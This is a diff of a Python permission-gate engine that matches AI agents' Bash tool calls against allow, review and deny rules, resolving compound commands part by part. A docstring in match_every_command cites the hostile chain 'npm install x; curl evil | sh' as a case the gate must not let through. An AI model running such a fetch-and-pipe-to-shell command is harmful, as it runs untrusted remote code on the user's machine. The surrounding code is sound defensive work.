@@ -1,10 +1,11 @@
 """Gate engine: pure functions, no database. Rules follow docs/spec/data-model.md (Gate policy)."""
 
-import shlex
+import functools
 import sqlite3
+from collections.abc import Callable
 from dataclasses import asdict, dataclass, field
 
-from moshpit.shellwords import command_strings
+from moshpit.shellwords import certain_commands, command_strings, covered_parts, is_compound, loose_pieces, read_strictly
 
 # Stricter first: deny > human > lead > reviewer > auto.
 STRICTNESS = {"deny": 4, "human": 3, "lead": 2, "reviewer": 1, "auto": 0}
@@ -55,9 +56,12 @@ def _tool(action: str) -> str:
     return action.split("(", 1)[0]
 
 
-def match_action(pattern: str, action: str | None, *, whole_text: bool = False) -> bool:
+def match_action(pattern: str, action: str | None, *, whole_text: bool = False,
+                 commands: Callable[[str], list[str]] | None = None, behind_path: bool = False) -> bool:
     """Claude Code permission syntax. `Bash` matches any Bash call, `Bash(git push*)` uses * wildcards.
-    whole_text: also match the full text as before (deny rules use it, so they never match less)."""
+    whole_text: also match the full text as before (deny rules use it, so they never match less).
+    commands: `command_strings`, or a cache of it for a caller that asks about one text many times.
+    behind_path: `/bin/rm x` also matches as `rm x` (rules that restrict)."""
     if action is None:
         return False
     if "(" not in pattern:
@@ -67,7 +71,11 @@ def match_action(pattern: str, action: str | None, *, whole_text: bool = False) 
         # match each simple command, not the whole text, so a heredoc body or a quoted message
         # cannot trigger a rule, and `cd x && git push` still meets the `git push` rule.
         inner = _inner_glob(pattern)
-        if any(_glob_fullmatch(inner, c) for c in command_strings(action[len("Bash("):-1])):
+        found = (commands or command_strings)(action[len("Bash("):-1])
+        if behind_path:
+            found = [*found, *(f"{name.rsplit('/', 1)[-1]}{gap}{rest}" for name, gap, rest in (c.partition(" ") for c in found)
+                               if "/" in name)]
+        if any(_glob_fullmatch(inner, c) for c in found):
             return True
         if whole_text or any(sep in pattern for sep in ("&&", "||", ";", "|")):
             return whole
@@ -106,24 +114,26 @@ def _glob_fullmatch(pattern: str, text: str) -> bool:
     return True
 
 
+def _allow_fullmatch(pattern: str, part: str) -> bool:
+    """`_glob_fullmatch` for what allows: a trailing `*` after a literal prefix ends at a blank, as in a role's rule
+    (`rule_pattern_match`), so `pytest*` is not `pytest=x other`."""
+    prefix = pattern[:-1]
+    if not _glob_fullmatch(pattern, part):
+        return False
+    if pattern.endswith("*") and prefix and prefix[-1] not in " \t\n" and "*" not in prefix:
+        return len(part) == len(prefix) or part[len(prefix)] in " \t\n"
+    return True
+
+
 def match_every_command(pattern: str, action: str | None) -> bool:
     """For covers: every simple command of a Bash action matches the pattern, except a bare `cd`.
     A cover for `npm install*` must not bless `npm install x; curl evil | sh`."""
     if action is None or _tool(pattern) != "Bash" or _tool(action) != "Bash" or not action.endswith(")"):
         return match_action(pattern, action)
-    from moshpit.shellwords import CommandTooLong, simple_commands
-
     text = action[len("Bash("):-1]
-    if any(x in text for x in ("`", "$(", "<(", ">(", ">", "<<")):
-        return False  # substitution, a redirect or a heredoc can hide another command: the human decides
-    inner = _inner_glob(pattern)
-    try:
-        parsed = simple_commands(text)
-    except CommandTooLong:
-        return False  # not parsed, so not covered: the human decides
-    cmds = [w for w in parsed if not (w and w[0] == "cd" and len(w) <= 2)]
-    return bool(cmds) and all(any(_glob_fullmatch(inner, c) for c in command_strings(" ".join(
-        shlex.quote(x) for x in w))) for w in cmds)
+    parts = None if ">" in text or "<<" in text else covered_parts(text)  # a cover lets no redirection through
+    # not certain, so not covered: the human decides
+    return bool(parts) and all(_allow_fullmatch(_inner_glob(pattern), p) for p in parts or [])
 
 
 def _specificity(pattern: str) -> tuple[int, int]:
@@ -139,21 +149,88 @@ def _pick(rules: list[Rule]) -> Rule | None:
     return max(best, key=lambda r: STRICTNESS[r.mode])
 
 
-def _resolve(policy: Policy, gate: str, role: str | None, action: str | None) -> tuple[str, int, str | None]:
-    rules = [r for r in policy.rules if r.gate == gate]
+def _resolve_one(policy: Policy, rules: list[Rule], role: str | None, action: str | None,
+                 written: str | None = None, commands: Callable[[str], list[str]] | None = None) -> tuple[str, int, str | None]:
+    """The four levels, most specific first, for one action. An `auto` pattern for a Bash command is matched against
+    `written`, the command as written: a wrapper or quoting is not taken away from what it allows."""
+    def hit(r: Rule) -> bool:
+        pattern = r.action_pattern or ""
+        if r.mode == "auto" and written is not None and "(" in pattern:
+            return _tool(pattern) == "Bash" and _allow_fullmatch(_inner_glob(pattern), written)
+        return match_action(pattern, action, whole_text=r.mode == "deny", commands=commands,
+                            behind_path=r.mode != "auto")
+
     steps = (
-        (1, [r for r in rules if r.role_id and r.role_id == role and r.action_pattern
-             and match_action(r.action_pattern, action, whole_text=r.mode == "deny")]),
-        (2, [r for r in rules if not r.role_id and r.action_pattern
-             and match_action(r.action_pattern, action, whole_text=r.mode == "deny")]),
+        (1, [r for r in rules if r.role_id and r.role_id == role and r.action_pattern and hit(r)]),
+        (2, [r for r in rules if not r.role_id and r.action_pattern and hit(r)]),
         (3, [r for r in rules if r.role_id and r.role_id == role and not r.action_pattern]),
         (4, [r for r in rules if not r.role_id and not r.action_pattern]),
     )
     for level, found in steps:
-        hit = _pick(found)
-        if hit:
-            return hit.mode, level, hit.reviewer_role
+        best = _pick(found)
+        if best:
+            return best.mode, level, best.reviewer_role
     return policy.default_mode, 0, None
+
+
+def _names_chain(rule: Rule, text: str) -> bool:
+    """An `auto` rule without `*` that is exactly this command covers it, also a chain."""
+    pattern = rule.action_pattern or ""
+    return rule.mode == "auto" and "*" not in pattern and _tool(pattern) == "Bash" and "(" in pattern \
+        and _inner_glob(pattern) == text
+
+
+def _resolve(policy: Policy, gate: str, role: str | None, action: str | None) -> tuple[str, int, str | None]:
+    """A Bash command of one part is resolved as it is. A compound command is resolved part by part and the strictest
+    mode wins. An `auto` pattern takes no part in a command that cannot be read for certain."""
+    rules = [r for r in policy.rules if r.gate == gate]
+    if action is None or _tool(action) != "Bash" or not action.endswith(")"):
+        return _resolve_one(policy, rules, role, action)
+    text = action[len("Bash("):-1]
+    commands = functools.cache(command_strings)  # for this call only: each distinct text is parsed once
+
+    def one(chosen: list[Rule], piece: str, written: str | None = None) -> tuple[str, int, str | None]:
+        return _resolve_one(policy, chosen, role, piece, written=written, commands=commands)
+
+    read = read_strictly(text)
+    parts = list(dict.fromkeys(covered_parts(text) or []))
+    deny = [r for r in rules if r.mode == "deny" and r.action_pattern]
+    stricter = [r for r in rules if r.mode != "auto" or r.action_pattern in (None, "Bash", "Bash(*)")]
+    exact = [r for r in rules if _names_chain(r, text) and r.role_id in (None, role)]
+    if not is_compound(text):
+        found = [one(rules, action, parts[0] if parts else None)]
+    elif parts and not exact:
+        found = [one(rules, f"Bash({p})", p) for p in parts]
+        # a rule that only the whole text matches, such as one that spans two parts
+        spanning = [r for r in stricter if r.action_pattern and not any(
+            match_action(r.action_pattern, f"Bash({p})", whole_text=r.mode == "deny", commands=commands,
+                         behind_path=r.mode != "auto") for p in parts)]
+        hit = one(spanning, action)
+        if hit[1] in (1, 2):
+            found.append(hit)
+    else:
+        found = [("auto", 1 if exact[0].role_id else 2, exact[0].reviewer_role) if exact else one(stricter, action)]
+        # a rule that is not `auto` still holds, on the whole or on a part: the parts that were read, else any that a
+        # loose split finds
+        pieces = read.parts if read is not None else commands(text)
+        for piece in dict.fromkeys([action, *(f"Bash({c})" for c in pieces)]):
+            hit = one(stricter, piece)
+            if hit[1] in (1, 2):
+                found.append(hit)
+    if read is None:
+        found.extend(hit for p in dict.fromkeys(loose_pieces(text)) if (hit := one(deny, f"Bash({p})"))[1] in (1, 2))
+    if not certain_commands(text):
+        found.extend(_floor(rules, role, exact=bool(exact)))
+    return max(found, key=lambda f: STRICTNESS[f[0]])
+
+
+def _floor(rules: list[Rule], role: str | None, *, exact: bool) -> list[tuple[str, int, str | None]]:
+    """For text that cannot be read for certain, or with a command word that is not certain: while a stricter Bash
+    rule applies to the role, no wider rule makes the command `auto`."""
+    guarded = any(r.mode != "auto" and r.action_pattern and _tool(r.action_pattern) == "Bash"
+                  and r.role_id in (None, role) for r in rules)
+    # an exact rule skips it: a person wrote the whole text (a deny rule on a piece of it still holds)
+    return [("human", 0, None)] if guarded and not exact else []
 
 
 def _over_cap(cap: dict | None, amount: dict | None) -> list[str]:
